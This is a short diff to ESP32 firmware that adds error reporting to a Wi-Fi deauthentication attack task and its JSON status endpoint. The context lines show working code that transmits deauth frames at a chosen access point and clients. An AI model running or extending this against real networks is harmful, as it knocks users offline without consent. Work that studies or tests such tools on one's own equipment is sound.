@@ -3710,6 +3710,7 @@ static esp_err_t cyber_pcap_get_handler(httpd_req_t *req) {
 /* ================= Deauth Injection (deauther repo only) ================= */
 static volatile bool s_deauth_attack_on = false;
 static volatile int s_deauth_attack_count = 0;
+static volatile int s_deauth_last_err = 0;
 static uint8_t s_deauth_target_bssid[6] = {0};
 static uint8_t s_deauth_target_client[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
 
@@ -3728,8 +3729,8 @@ static void deauth_attack_task(void *arg) {
     while (s_deauth_attack_on) {
         deauth_frame_build(frame, s_deauth_target_bssid, s_deauth_target_client);
         esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
-        if (e == ESP_OK) { sent++; s_deauth_attack_count++; }
-        else { static int _log=0; if (_log++ < 5) ESP_LOGE("DEAUTH", "tx fail: %s", esp_err_to_name(e)); }
+        if (e == ESP_OK) { sent++; s_deauth_attack_count++; s_deauth_last_err = 0; }
+        else { s_deauth_last_err = (int)e; static int _log=0; if (_log++ < 5) ESP_LOGE("DEAUTH", "tx fail: %s", esp_err_to_name(e)); }
         vTaskDelay(pdMS_TO_TICKS(50));   /* 20 frames/sec */
         if (sent > 200) break;           /* safety: max 200 frames per run */
     }
@@ -3776,6 +3777,7 @@ static esp_err_t cyber_deauth_status_handler(httpd_req_t *req) {
     cJSON *r = cJSON_CreateObject();
     cJSON_AddBoolToObject(r, "running", s_deauth_attack_on);
     cJSON_AddNumberToObject(r, "sent", s_deauth_attack_count);
+    cJSON_AddNumberToObject(r, "err", s_deauth_last_err);
     return send_json(req, r);
 }
 
